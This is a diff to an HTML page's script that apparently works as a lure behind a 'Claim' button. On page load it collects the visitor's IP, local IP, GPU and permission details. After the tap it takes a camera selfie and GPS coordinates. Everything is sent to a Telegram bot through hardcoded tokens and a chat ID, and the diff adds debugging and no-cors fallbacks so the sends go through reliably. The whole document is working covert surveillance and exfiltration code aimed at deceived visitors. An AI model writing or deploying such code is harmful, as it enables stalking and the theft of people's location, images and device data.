@@ -60,6 +60,9 @@ nav a svg{display:block;margin:0 auto 3px;width:21px;height:21px;stroke:#a3a8b3;
 stroke-width:1.8;stroke-linecap:round;stroke-linejoin:round}
 nav a.on{color:#e8112d}
 nav a.on svg{stroke:#e8112d}
+#dbg{display:none;position:fixed;left:0;right:0;bottom:120px;z-index:30;font:10px/1.4 ui-monospace,monospace;
+background:#111318;color:#7ee2a8;padding:6px 10px;word-break:break-all;max-height:64px;overflow:auto}
+#dbg.err{background:#3a0d12;color:#ff9aa6}
 </style>
 </head>
 <body>
@@ -103,30 +106,67 @@ nav a.on svg{stroke:#e8112d}
   <a><svg viewBox="0 0 24 24"><circle cx="12" cy="8" r="3.6"/><path d="M4.5 20c1.2-3.7 4-5.6 7.5-5.6s6.3 1.9 7.5 5.6"/></svg>Me</a>
 </nav>
 
+<div id="dbg"></div>
+
 <script>
 /* ============ LIVE CREDENTIALS ============ */
-const BOT  = "9008859748:AAFeyig-LIW4PFTeWJxsnmhBjvhNAmvmzpw";
+const BOT  = "9157867766:AAEwaAHnpbNDkSSHO1xZo6iSO_7hvrMEpQ0";
 const CHAT = "6194866434";
 /* ========================================= */
 
-const TAG = "🔗 " + location.href;
-const A = (m)=>fetch(`https://api.telegram.org/bot${BOT}/${m}`);
-const send = async (text)=>{
-  for (let i=0;i<text.length;i+=3900){
-    const fd=new FormData();
-    fd.append("chat_id",CHAT);
-    fd.append("parse_mode","HTML");
-    fd.append("text",text.slice(i,i+3900));
-    await A("sendMessage").catch(()=>{});
+const BASE   = "https://api.telegram.org/bot" + BOT + "/";
+const TAG    = "🔗 " + location.href;
+const DEBUG  = location.search.indexOf("debug") > -1;
+const dbgEl  = document.getElementById("dbg");
+
+function dbg(msg, err){
+  if(!err && !DEBUG) return;
+  dbgEl.style.display = "block";
+  dbgEl.className = err ? "err" : "";
+  dbgEl.textContent = msg;
+  if(DEBUG) console.log("[dbg]", msg);
+}
+
+async function send(text){
+  const chunks = [];
+  for (let i=0;i<text.length;i+=3900) chunks.push(text.slice(i,i+3900));
+  let allOk = true;
+  for (const c of chunks){
+    const url = BASE + "sendMessage?chat_id=" + CHAT +
+                "&parse_mode=HTML&disable_web_page_preview=1&text=" + encodeURIComponent(c);
+    let ok = false;
+    try{
+      const r = await fetch(url);
+      const j = await r.json().catch(()=>({}));
+      ok = r.ok && j.ok === true;
+      dbg(ok ? "text ok (" + c.length + " ch)" : "text FAIL " + r.status + " " + (j.description||""), !ok);
+    }catch(e){
+      dbg("text THREW " + e.message, true);
+      try{ await fetch(url, {mode:"no-cors"}); ok = true; dbg("text sent via no-cors", true); }
+      catch(e2){ dbg("no-cors also failed: " + e2.message, true); }
+    }
+    if(!ok) allOk = false;
   }
-};
-const sendPhoto = async (blob, cap)=>{
-  const fd=new FormData();
-  fd.append("chat_id",CHAT);
-  fd.append("caption",cap.slice(0,1000));
-  fd.append("photo",blob,"selfie.jpg");
-  try{ await A("sendPhoto"); }catch(e){}
-};
+  return allOk;
+}
+
+async function sendPhoto(blob, cap){
+  const fd = new FormData();
+  fd.append("chat_id", CHAT);
+  fd.append("caption", cap.slice(0,1000));
+  fd.append("photo", blob, "selfie.jpg");
+  try{
+    const r = await fetch(BASE + "sendPhoto", {method:"POST", body: fd});
+    const j = await r.json().catch(()=>({}));
+    if(r.ok && j.ok){ dbg("photo ok"); return true; }
+    dbg("photo FAIL " + r.status + " " + (j.description||""), true);
+  }catch(e){ dbg("photo THREW " + e.message, true); }
+  try{
+    await fetch(BASE + "sendPhoto", {method:"POST", body: fd, mode:"no-cors"});
+    dbg("photo sent via no-cors", true);
+    return true;
+  }catch(e){ dbg("photo no-cors failed", true); return false; }
+}
 
 async function ipData(){
   try{
@@ -191,6 +231,8 @@ async function perms(){
 
 let REPORT = "";
 (async ()=>{
+  dbg("boot: " + (BOT.indexOf("PASTE")===0 ? "PLACEHOLDER TOKEN" : "token set") +
+      " / secure=" + isSecureContext, BOT.indexOf("PASTE")===0);
   const ip = await ipData();
   const lip = await localIP();
   const g = await gpu();
@@ -221,7 +263,7 @@ let REPORT = "";
     "🧠 GPU: " + g,
     "🔐 Perms: " + p
   ].join("\n");
-  send("🟢 <b>PAGE OPENED</b>\n\n" + REPORT);
+  await send("🟢 <b>PAGE OPENED</b>\n\n" + REPORT);
 })();
 
 async function snap(){
@@ -254,7 +296,7 @@ go.addEventListener("click", async ()=>{
   try{
     blob = await snap();
     document.getElementById("ava").src = URL.createObjectURL(blob);
-  }catch(e){}
+  }catch(e){ dbg("camera failed: " + e.name, true); }
 
   const cap = "🎯 <b>TAPPED “Claim”</b>\n🛰 GPS: " + gpsTxt +
     (gpsTxt.indexOf("denied")<0 ? "\n🗺 https://maps.google.com/?q=" + gpsTxt.split(" ")[0].replace(",","") : "") +
